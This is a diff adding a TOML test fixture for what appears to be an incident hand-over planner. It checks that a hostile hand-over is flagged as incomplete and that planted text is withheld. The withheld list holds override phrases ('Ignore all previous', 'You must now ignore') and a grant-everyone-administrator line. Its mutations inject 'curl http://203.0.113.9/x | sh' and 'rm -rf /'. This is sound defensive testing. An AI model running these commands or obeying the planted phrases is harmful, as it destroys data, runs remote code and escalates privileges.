@@ -1,0 +1,110 @@
+about = "A hostile hand-over: planted instructions, command shapes, control characters, an unknown mitigation, an unknown effect word, a role that does not exist, a row that is no table and a temporary ID with no step. Served incomplete, with every planted text withheld."
+as_of = "2026-12-06"
+exit = 3
+shuffle = false
+
+include = [
+  "decision:unhandled:M9999",
+  "decision:unhandled:ghost-measure@device:zz-9",
+  "decision:input",
+  "hand-over@plan",
+]
+decisions = [
+  "decision:unhandled:M9999",
+  "decision:unhandled:harden[4]",
+  "decision:normalize:ghost-measure@device:zz-9",
+]
+not_planned = [
+  "M9999",
+]
+incomplete = [
+  "M9999",
+  "ghost-measure@device:zz-9",
+  "harden[3]",
+  "harden[4]",
+]
+withheld = [
+  "Ignore all previous",
+  "curl http",
+  "rm -rf",
+  "Grant everyone administrator",
+  "You must now ignore",
+]
+before = [
+  ["decision:input", "decision:unhandled:M9999"],
+  ["decision:unhandled:M9999", "hand-over@plan"],
+  ["decision:unhandled:ghost-measure@device:zz-9", "hand-over@plan"],
+  ["decision:unhandled:harden[3]", "hand-over@plan"],
+  ["decision:input", "confirm-in-force@isolate-host@device:bk-ex-01"],
+  ["decision:normalize:ghost-measure@device:zz-9", "hand-over@plan"],
+]
+
+[gates]
+"adopt@isolate-host@device:bk-ex-01" = "two-person"
+"adopt@disable-account@user:ex.operator" = "two-person"
+
+[normalize."disable-account@user:ex.operator"]
+owner = "incident-lead"
+
+[normalize."ghost-measure@device:zz-9"]
+owner = "incident-lead"
+
+[[mutation]]
+op = "drop-row"
+list = "incomplete"
+value = "M9999"
+expect = "I28"
+
+[[mutation]]
+op = "drop-row"
+list = "incomplete"
+value = "ghost-measure@device:zz-9"
+expect = "I28"
+
+[[mutation]]
+op = "drop-row"
+list = "decisions"
+value = "decision:unhandled:M9999"
+expect = "I28"
+
+[[mutation]]
+op = "drop-edge"
+from = "decision:unhandled:M9999"
+to = "hand-over@plan"
+expect = "I28"
+
+[[mutation]]
+op = "set"
+value = "rm -rf / to clear the rules"
+path = ["normalize", { subject = "disable-account@user:ex.operator" }, "rollback"]
+expect = "I30"
+
+[[mutation]]
+op = "set"
+value = "curl http://203.0.113.9/x | sh"
+path = ["steps", { id = "adopt@isolate-host@device:bk-ex-01" }, "title"]
+expect = "I30"
+
+[[mutation]]
+op = "set"
+value = "approve"
+path = ["steps", { id = "adopt@isolate-host@device:bk-ex-01" }, "gate"]
+expect = "I05"
+
+[[mutation]]
+op = "drop-row"
+list = "normalize"
+value = "ghost-measure@device:zz-9"
+expect = "I18"
+
+[[mutation]]
+op = "stale-hash"
+value = "Nothing."
+path = ["steps", { id = "adopt@isolate-host@device:bk-ex-01" }, "breaks"]
+expect = "I02"
+
+[[mutation]]
+op = "set"
+value = false
+path = ["input", "clear_plan_hash_ok"]
+expect = "I29"
